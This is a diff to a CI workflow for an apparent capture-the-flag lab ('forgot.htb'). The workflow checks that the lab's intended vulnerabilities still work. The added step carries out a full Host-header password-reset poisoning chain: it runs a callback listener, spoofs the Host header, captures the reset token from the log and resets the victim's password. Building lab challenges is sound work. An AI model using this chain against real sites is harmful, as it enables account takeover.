@@ -70,6 +70,23 @@ jobs:
             -L http://127.0.0.1:18080/escalate -o /tmp/forgot-escalate-submit.html
           grep -q 'queued for administrator review' /tmp/forgot-escalate-submit.html
           docker exec forgot-ci mysql --protocol=socket -N -e "SELECT COUNT(*) FROM app.escalate WHERE user='robert-dev-10090' AND issue='Support portal question'" | grep -qx "1"
+      - name: Verify Host-header reset visitor and token callback
+        run: |
+          set -euo pipefail
+          docker exec -d forgot-ci sh -c 'nohup python3.8 -m http.server 18080 --bind 127.0.0.1 >/tmp/forgot-reset-callback.log 2>&1 &'
+          curl -fsS -H 'Host: 127.0.0.1:18080' \
+            'http://127.0.0.1:18080/forgot?username=robert-dev-10090' >/tmp/forgot-reset-response
+          grep -q 'Password reset link has been sent' /tmp/forgot-reset-response
+          for attempt in $(seq 1 45); do
+            if docker exec forgot-ci grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log; then break; fi
+            sleep 1
+          done
+          reset_path="$(docker exec forgot-ci sed -n 's/.*"GET \\(\\/reset?token=[^ ]*\\) HTTP\\/.*/\\1/p' /tmp/forgot-reset-callback.log | tail -n 1)"
+          test -n "$reset_path"
+          curl -fsS -H 'Host: forgot.htb' -X POST \
+            --data-urlencode 'password=not-known-to-player' \
+            --data-urlencode 'confirm=not-known-to-player' \
+            "http://127.0.0.1:18080${reset_path}" | grep -q 'Password updated'
       - name: Verify vulnerable TensorFlow parser and ML gate
         run: |
           docker exec forgot-ci /opt/forgot/venv/bin/python - <<'PY'
